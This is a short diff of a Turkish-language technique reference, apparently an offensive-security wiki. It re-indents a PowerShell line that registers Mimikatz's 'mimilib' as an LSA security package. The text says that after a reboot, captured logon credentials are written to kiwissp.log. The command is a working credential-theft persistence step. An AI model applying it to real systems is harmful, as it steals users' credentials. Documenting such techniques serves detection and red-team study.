@@ -19,7 +19,7 @@ Tipik bir mevcut değer `kerberos`, `msv1_0`, `schannel`, `wdigest`, `tspkg` ve 
 Mevcut paketleri değiştirmeden `mimilib` ekleyin:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Yeniden başlatmanın ardından paket LSA'ya yüklenir ve bu implementation tarafından yakalanan sonraki kimlik bilgileri `C:\Windows\System32\kiwissp.log` dosyasına yazılır.<sup>[[2]](#references)[[3]](#references)</sup>
